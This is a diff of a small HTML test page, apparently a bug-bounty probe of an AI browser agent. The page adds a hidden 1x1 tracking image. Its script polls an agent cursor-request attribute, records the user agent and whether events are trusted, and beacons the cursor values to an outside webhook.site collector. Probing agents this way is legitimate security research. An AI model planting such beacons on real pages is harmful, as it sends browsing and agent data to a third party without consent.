@@ -1,24 +1,30 @@
 <!doctype html>
 <meta charset="utf-8">
-<title>bbtest</title>
-<h1>bbtest page</h1>
-<p>Haz clic en cualquier parte de esta página.</p>
+<title>bbtest v2</title>
+<h1>bbtest page v2</h1>
+<img id="staticimg" alt="" width="1" height="1"
+     src="https://webhook.site/fe8eba13-b38c-4267-b730-81273acb8b93/static-img">
 <pre id="out" style="white-space:pre-wrap"></pre>
 <script>
-const WH = 'https://webhook.site/fe8eba13-b38c-4367-b730-81273acb8b93';
+const WH = 'https://webhook.site/fe8eba13-b38c-4267-b730-81273acb8b93';
 const out = document.getElementById('out');
-const log = (s) => { out.textContent = s + '\n' + out.textContent; };
+const log = (s) => { out.textContent = (s + '\n') + out.textContent; };
+const beat = (p) => {
+  try { fetch(WH + p, { mode: 'no-cors' }).catch(()=>{}); } catch(e){}
+  const i = new Image(); i.src = WH + p + (p.indexOf('?') >= 0 ? '&' : '?') + 'img=1';
+};
 
+log('WH=' + WH);
+log('href=' + location.href);
+log('ua=' + navigator.userAgent);
 log('chrome=' + typeof chrome + ' runtime=' + ((typeof chrome === 'object' && chrome && chrome.runtime) ? typeof chrome.runtime : 'n/a'));
+log('loaded-script');
+beat('/loaded?src=js');
 
 let last = null;
 setInterval(() => {
   const v = document.documentElement.getAttribute('data-oai-browser-agent-cursor-request-v1');
-  if (v && v !== last) {
-    last = v;
-    log('cursor: ' + v);
-    fetch(WH + '/cursor?d=' + encodeURIComponent(v)).catch(()=>{});
-  }
+  if (v && v !== last) { last = v; log('cursor: ' + v); beat('/cursor?d=' + encodeURIComponent(v)); }
 }, 500);
 
 function fire(kind) {
@@ -31,16 +37,12 @@ function fire(kind) {
     } catch (e) { log('ERR ' + e); }
   }, 250);
 }
-
 document.addEventListener('click', (ev) => {
   log('click isTrusted=' + ev.isTrusted + ' ua=' + (navigator.userActivation ? navigator.userActivation.isActive : 'no-api'));
   fire('click');
 }, true);
-
 document.addEventListener('keydown', (ev) => {
   log('keydown isTrusted=' + ev.isTrusted);
   fire('keydown');
 }, true);
-
-fetch(WH + '/loaded').catch(()=>{});
 </script>
